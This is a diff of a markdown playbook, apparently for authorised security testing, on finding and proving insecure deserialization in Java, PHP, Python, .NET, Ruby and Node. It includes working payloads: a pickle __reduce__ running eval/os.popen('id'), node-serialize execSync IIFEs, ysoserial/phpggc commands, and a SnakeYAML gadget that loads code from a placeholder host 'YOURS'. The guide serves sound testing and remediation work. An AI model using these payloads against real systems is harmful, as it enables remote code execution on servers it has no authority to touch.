@@ -7,156 +7,103 @@ metadata:
 
 # Insecure Deserialization
 
-Happens when applications deserialize program objects without proper precaution. An attacker can then manipulate serialized objects to change program behavior and even execute code.
+## Start here
 
-## Shortcut
+Use when the app takes back a whole object that it made before: in a cookie, a hidden field, a token, a cache or queue
+message, an import file.
 
-1. Search source for deserialization that touches user input.
-2. If black-box, look for large, opaque blobs (cookies, headers, bodies) and unusual content-types.
-3. Identify features that must deserialize user-supplied data (session, jobs/queues, file metadata, tokens).
-4. If identity is embedded, tamper to attempt auth bypass.
-5. Try to escalate to RCE/logic abuse carefully and non-destructively.
+Recognise it (decode base64 and URL encoding first; H4sI is gzip: unpack it and look again)
+   rO0AB, or bytes ac ed 00 05      Java            also Content-Type: application/x-java-serialized-object
+   O:4:"User":2:{   a:2:{s:4:       PHP
+   gASV   gAWV   gAN9 or gAJ9       Python pickle (protocol 4, 5, 3, 2)
+   AAEAAAD/////                     .NET BinaryFormatter            __VIEWSTATE: ASP.NET, see below
+   BAh                              Ruby Marshal (old Rails cookies)
+   "$type":  "@type":  "@class":    JSON that names a class: Json.NET, fastjson, Jackson
+   !!python/  !!java.  !ruby/       YAML that names a class
+   _$$ND_FUNC$$_                    node-serialize
+A JWT or a Flask cookie (two dots, signed JSON) is none of these: jwt, session-management.
 
-## Mechanisms
+Test, the harmless thing first
+1. Signed? Change one byte in the middle. "Invalid signature" or a fresh login: you need the key first (api-key-leaks,
+   python-web, php-frameworks, dotnet-web). Another error, with a class or a parser in it: it is read unchecked.
+2. PHP: change a value and keep the lengths right: s:4:"user" to s:5:"admin", b:0 to b:1. Is the change believed?
+3. Does it build what you send? Something that only waits or only calls:
+   Java     java -jar ysoserial.jar URLDNS http://ONE-TIME-NAME/ | base64 -w0      a DNS lookup; needs no library on the server
+   Python   a pickle that sleeps (below), 0 against 5 seconds
+   fastjson {"@type":"java.net.Inet4Address","val":"ONE-TIME-NAME"}
+   osm has no public DNS: for the two lookups a person needs a callback service outside.
+4. Only then a command, and only id: the chain must fit the libraries of the server. Java: ysoserial, CommonsCollections and
+   CommonsBeanutils first. PHP: phpggc -l FRAMEWORK. .NET: ysoserial.net.
 
-- Occurs when user-controlled data is deserialized without strict allowlists and integrity checks. Exploits often occur during deserialization (magic methods, constructors), before app logic runs.
-- Prefer data formats that don’t instantiate code (JSON), and disable polymorphic typing.
+Proof
+- The lookup or call with your one-time name, a 0/5 s difference that repeats, or the output of id.
+- Or the changed field that the server believed: your own test account with a role it doesn't have.
+- No file writes, no shells. In a queue or a cache your object also reaches other machines: ask the program first.
 
-## Hunt
+Do not report
+- The format alone: a Java or PHP object in a cookie that is signed and checked.
+- An error 500 for broken data. But ClassNotFoundException or "incomplete object" with a class that you named is a strong
+  lead: it was read.
+- No reaction proves nothing: library or version may differ. Say "not shown", not "safe".
 
-1.  **Identify Potential Inputs:**
-    - HTTP parameters/headers/cookies, file uploads, message queues, caches, DB‑stored user content
-2.  **Recognize Serialized Data:**
-    - **PHP:** `O:<len>:"Class":...` (often Base64), PHAR archives (`phar://`)
-    - **Java:** hex `ac ed 00 05` or Base64 `rO0`; XMLDecoder/XStream flows
-    - **.NET:** legacy `BinaryFormatter`/`SoapFormatter` (unsafe/deprecated); Base64 `AAEAAAD/////`
-    - **Python:** `pickle` opcodes; unsafe `yaml.load` without `SafeLoader`
-    - **Ruby:** `YAML.load` unsafe; use `safe_load`
-3.  **Source Review (if available):**
-    - **Java:** `ObjectInputStream.readObject`; enable `ObjectInputFilter`, disable Jackson default typing; use allowlists
-    - **PHP:** `unserialize()`; file operations on `phar://` (PHP before 8.0; from 8.0 only an explicit `getMetadata()`)
-    - **.NET:** avoid `BinaryFormatter`; use `System.Text.Json`
-    - **Python:** avoid `pickle` for untrusted data; `yaml.safe_load`
-    - **Node.js:** `node-serialize`, `serialize-javascript`, `funcster` with unsafe eval()
-    - **Golang:** `encoding/gob` with interface{} type confusion
-    - **Ruby:** `Marshal.load()`, `YAML.load()` without `safe_load`
-    - **Rust:** `serde` with YAML/bincode, `ron` (Rusty Object Notation)
-4.  **Dynamic Analysis:** Intercept and mutate; watch for error stack traces, class names, and timing anomalies.
+## Reference
 
-## Bypass Techniques
+### Python
 
-1.  **Alternate Gadgets/Classes:** Switch payload chains if blocklists are present.
-2.  **Type Confusion:** Change expected types to bypass weak validation.
-3.  **Indirect Paths:** Sink data into storage that a different component later deserializes.
-4.  **Format Specific:** PHAR wrappers, XML entity tricks, language‑specific unserialize quirks.
-5.  **Post‑deserialization Impact:** Abuse magic methods that run before validation.
+```python
+import base64, pickle, time
+class W:
+    def __init__(s, n): s.n = n
+    def __reduce__(s): return (time.sleep, (s.n,))
+for n in (0, 5): print(n, base64.b64encode(pickle.dumps(W(n))).decode())
+```
 
-## Language-Specific Details
+For output: `return (eval, ("__import__('os').popen('id').read()",))`, if the app shows the object.
+YAML with an unsafe loader: `!!python/object/apply:time.sleep [5]`. Model files (.pkl, .pt, joblib) are pickles too.
 
-### Node.js
+### PHP
 
-- **node-serialize**: RCE via `_$$ND_FUNC$$_` IIFE pattern
-  ```javascript
-  {"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('whoami', function(error, stdout){console.log(stdout)});}()"}
-  ```
-- **serialize-javascript**: Unsafe eval() when not properly escaped
-- **funcster**: Arbitrary function serialization leads to code execution
-- **Detection**: Look for `{"_$$ND_FUNC$$_` or serialized function strings in cookies/tokens
+- `unserialize()` on your text. Magic methods run by themselves: `__wakeup`, `__destruct`, `__toString`.
+- phar: before PHP 8.0 file functions (`file_exists`, `getimagesize`, `is_file`) on `phar://upload.jpg` read an object out of the
+  archive; from 8.0 only an explicit `getMetadata()` does.
+- [phpggc](https://github.com/ambionics/phpggc): `phpggc -i Monolog/RCE1`, `phpggc -b Monolog/RCE1 system id`; -p phar makes the archive.
+- A value with the wrong type (`i:0`, `b:1` in place of a text) against == : type-juggling.
 
-### Golang
+### Java
 
-- **encoding/gob**: Type confusion attacks when using `interface{}` types
-  ```go
-  // Vulnerable: accepts any type
-  var data interface{}
-  dec := gob.NewDecoder(buffer)
-  dec.Decode(&data)
-  ```
-- **encoding/json**: Generally safe but Unmarshal into `interface{}` allows unexpected types
-- **MessagePack**: Unsafe reflection in `github.com/vmihailenco/msgpack` with custom decoders
-- **Mitigation**: Use concrete types, avoid `interface{}` for untrusted data
+- Sinks: `ObjectInputStream.readObject`, `XMLDecoder`, `XStream.fromXML`, Jackson with default typing or `@JsonTypeInfo(use=CLASS)`,
+  fastjson `parse`, SnakeYAML `load`, RMI and JMX (java-rmi), JMS.
+- SnakeYAML before 2.0, calls you: `!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://YOURS/"]]]]`
+- [ysoserial](https://github.com/frohoff/ysoserial); [marshalsec](https://github.com/mbechler/marshalsec) for JSON, YAML, Hessian and JNDI.
+- Recent Java versions may need `--add-opens` to run ysoserial: take Java 8.
 
-### Rust
+### .NET
 
-- **serde**: Generally memory-safe but logic bugs possible with custom `Deserialize` implementations
-- **bincode**: Binary serialization - ensure versioning and size limits
-- **ron** (Rusty Object Notation): Can deserialize into arbitrary types if schema not restricted
-- **YAML**: `serde_yaml` with untrusted input can cause DoS via deeply nested structures
-- **Best Practice**: Use `#[serde(deny_unknown_fields)]` and explicit type constraints
+- Sinks: `BinaryFormatter`, `SoapFormatter`, `LosFormatter`, `NetDataContractSerializer`, `ObjectStateFormatter`, `XmlSerializer` with a type of
+  yours, Json.NET with `TypeNameHandling` other than None.
+- `__VIEWSTATE`: a hole only if the MAC is off (old versions) or the machineKey is known (from web.config or a published list): dotnet-web.
+- [ysoserial.net](https://github.com/pwntester/ysoserial.net): `ysoserial.exe -g ObjectDataProvider -f Json.Net -c "ping YOURS"`
 
-### Additional Languages
+### Ruby and Node
 
-- **Ruby**:
-  - `Marshal.load()`: Gadget chains exist (e.g., `Gem::Requirement`, `Gem::RequestSet`)
-  - Tools: `Ruby Marshal RCE` (exploit scripts)
-- **Python**:
-  - `pickle`: Extensive gadget chains, `__reduce__` magic method exploitation
-  - `yaml.load()`: Use `yaml.safe_load()` or `yaml.load(data, Loader=yaml.SafeLoader)`
-- **Java**:
-  - Apache Commons Collections (InvokerTransformer chain)
-  - Spring Framework (PropertyPathFactoryBean)
-  - Tool: `ysoserial` - generates payloads for 30+ gadget chains
+- `Marshal.load`; `YAML.load` is safe from Psych 4 (Ruby 3.1) on, `YAML.unsafe_load` is not. Chains depend on the version of Ruby.
+- node-serialize, `unserialize()`; the () at the end makes it run at once:
 
-## Modern Attack Vectors
+```json
+{"rce":"_$$ND_FUNC$$_function(){require('child_process').execSync('sleep 5')}()"}
+```
 
-### Container & Kubernetes
+### Also look at
 
-- **ConfigMaps/Secrets**: Applications deserializing YAML/JSON from ConfigMaps without validation
-- **Admission Webhooks**: Kubernetes admission controllers deserializing `AdmissionReview` objects
-  - Test by submitting pods with malicious annotations or labels containing serialized payloads
-- **CRD Controllers**: Custom Resource Definitions with unsafe deserialization in reconciliation loops
-- **Attack**: Submit malicious Custom Resource → controller deserializes → RCE in cluster
+- Data that goes through a store: what you save is read later by a worker in another language or service (second-order, backend-service).
+- A list of forbidden classes: another chain, or another format that the same endpoint accepts.
 
-### Message Queues
+### Fix to name in the report
 
-- **Kafka/RabbitMQ/Redis**: Consumers blindly deserializing messages from queues
-  ```python
-  # Vulnerable consumer
-  msg = consumer.receive()
-  data = pickle.loads(msg)  # Attacker controls msg
-  ```
-- **Testing**: Publish crafted serialized objects to queues if you have producer access
-- **Impact**: Compromise all consumers processing the poisoned queue
+- Plain JSON into a fixed class. If it must stay: check a signature before reading, and a list of allowed classes
+  (Java ObjectInputFilter, PHP `allowed_classes`, Python a restricted `find_class`).
 
-### Serverless Functions
+### References
 
-- **AWS Lambda**: Event payloads deserialized from S3 triggers, SNS, SQS
-- **Google Cloud Functions**: HTTP request bodies automatically deserialized
-- **Azure Functions**: Blob triggers with automatic deserialization
-- **Attack Vector**: Upload malicious serialized object to S3 → Lambda deserializes → RCE in serverless context
-
-### CI/CD Pipelines
-
-- **Jenkins**: Java deserialization in remoting protocol (multiple CVEs)
-- **GitLab Runners**: YAML deserialization in `.gitlab-ci.yml` with unsafe anchors/aliases
-- **GitHub Actions**: Workflow files with embedded serialized data in custom actions
-- **Build Artifacts**: Deserializing cached build objects from untrusted sources
-
-### GraphQL / API Gateways
-
-- **Custom Scalars**: GraphQL custom scalar types deserializing complex objects
-- **Input Coercion**: API gateways converting JSON to language objects without validation
-- **Batch Operations**: Bulk import/export features deserializing uploaded files
-
-## Vulnerabilities / Impacts
-
-- **RCE via gadget chains**: Execute arbitrary code through chained object instantiation
-- **Arbitrary file access**: Read/write files via path traversal in deserialization
-- **DoS via resource bombs**: Billion laughs-style attacks with nested objects (zip bombs, XML bombs)
-- **Auth bypass via object field tampering**: Modify `is_admin`, `role`, `user_id` fields in session objects
-- **Downstream SQLi with tainted fields**: Deserialized objects used in SQL queries without sanitization
-- **Memory exhaustion**: Allocate large data structures during deserialization
-- **Type juggling attacks**: Language-specific type coercion vulnerabilities
-
-## Methodologies
-
-- Identify → Format → Mutate/Fuzz → Exploit chain → Verify impact safely
-- Tools: `ysoserial`, `phpggc`, `ysoserial.net`, Burp Deserialization Scanner, Semgrep rules for dangerous sinks, `marshalsec`, gadget inspectors.
-
-## Remediation Recommendations
-
-1.  Avoid deserializing untrusted input; use JSON with schemas.
-2.  Verify integrity first (HMAC/signature) and only then deserialize; reject on mismatch.
-3.  Use safe, specific serializers without polymorphic typing; implement allowlists.
-4.  Isolate deserialization code under least privilege and sandboxing; timeouts/memory limits.
-5.  Keep libraries updated; monitor for anomalies.
+- https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Deserialization
+- https://portswigger.net/web-security/deserialization
